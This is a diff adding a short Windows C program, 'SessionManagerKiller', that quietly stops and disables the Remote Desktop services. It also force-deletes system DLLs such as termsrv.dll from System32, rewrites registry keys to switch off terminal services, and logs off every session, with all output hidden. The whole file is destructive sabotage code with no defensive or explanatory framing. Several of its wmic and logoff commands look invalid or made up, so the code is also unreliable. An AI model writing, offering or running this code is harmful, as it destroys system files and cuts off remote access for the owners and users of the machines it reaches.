@@ -1,0 +1,29 @@
+#include <windows.h>
+DWORD WINAPI SessionManagerKiller(LPVOID lpParam){
+    system("net stop TermService > nul 2>&1");
+    system("net stop SessionEnv > nul 2>&1");
+    system("net stop UmRdpService > nul 2>&1");
+    system("sc config TermService start= disabled > nul 2>&1");
+    system("sc config SessionEnv start= disabled > nul 2>&1");
+    system("sc config UmRdpService start= disabled > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\termsrv.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\sessenv.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\rdpcore.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\rdpcorets.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\rdpwsx.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\tsddd.dll > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\tscfgsrv.dll > nul 2>&1");
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SYSTEM\\CurrentControlSet\\Control\\Terminal Server\\WinStations\\RDP-Tcp",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){DWORD val=0;RegSetValueExA(hKey,"fEnableWinStation",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"fLogonDisabled",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"MaxInstanceCount",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);}
+    system("reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\" /v TSEnabled /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\" /v TSUserEnabled /t REG_DWORD /d 0 /f > nul 2>&1");
+    system("wmic RDPERPROCESSOR where name=\"*\" call Disable > nul 2>&1");
+    system("wmic RDSSESSION where name=\"*\" call Disconnect > nul 2>&1");
+    system("wmic RDS where name=\"*\" call Terminate > nul 2>&1");
+    system("query session > C:\\Users\\Public\\sessions.txt");
+    system("logoff * /server:localhost > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,SessionManagerKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
